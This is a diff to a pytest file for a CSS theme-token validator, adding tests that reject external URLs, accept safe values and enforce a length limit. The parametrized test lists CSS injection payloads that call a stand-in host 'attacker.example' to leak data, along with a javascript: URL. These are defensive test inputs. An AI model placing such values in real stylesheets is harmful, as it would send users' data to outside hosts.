@@ -2,9 +2,11 @@ import pytest
 
 from cssthema.domain.palettes.builtin import (
     BUILTIN_PALETTES,
+    MAX_TOKEN_VALUE,
     TOKEN_NAMES,
     ordered_tokens,
     palette_to_css_vars,
+    unsafe_token,
     validate_tokens,
 )
 
@@ -61,3 +63,37 @@ def test_unsafe_tokens_are_rejected(tokens: dict[str, str]) -> None:
 def test_ordered_tokens() -> None:
     tokens = {"radius": "4px", "zeta": "1", "bg": "#000", "alpha": "2", "fg": "#fff"}
     assert list(ordered_tokens(tokens)) == ["bg", "fg", "radius", "alpha", "zeta"]
+
+
+@pytest.mark.parametrize(
+    "value",
+    [
+        "url(https://attacker.example/leak?k=a)",
+        "url(//attacker.example/x)",
+        "var(--ct-x, url(https://attacker.example/x))",
+        'image-set("https://attacker.example/x" 1x)',
+        'url("javascript:alert(1)")',
+    ],
+)
+def test_tokens_may_not_load_external_urls(value: str) -> None:
+    problem = unsafe_token({"bg": "#000", "leak": value})
+    assert problem is not None and "leak" in problem
+
+
+def test_safe_token_values_pass() -> None:
+    tokens = {
+        "bg": "#0b1020",
+        "bg-image": "linear-gradient(180deg, #000 0%, rgba(0, 0, 0, 0.5) 100%)",
+        "wallpaper": "url(data:image/png;base64,iVBORw0KGgo=)",
+        "font": '"Inter", system-ui, sans-serif',
+        "shadow": "0 1px 2px rgb(0 0 0 / 30%)",
+    }
+    assert unsafe_token(tokens) is None
+    # Een host uit de allowlist van de installatie mag, zoals in de CSS van een thema.
+    assert unsafe_token({"img": "url(https://cdn.example/a.png)"}, ["cdn.example"]) is None
+
+
+def test_token_values_have_a_length_limit() -> None:
+    validate_tokens({"bg": "#" + "0" * (MAX_TOKEN_VALUE - 1)})
+    with pytest.raises(ValueError, match="te lang"):
+        validate_tokens({"bg": "#" + "0" * MAX_TOKEN_VALUE})
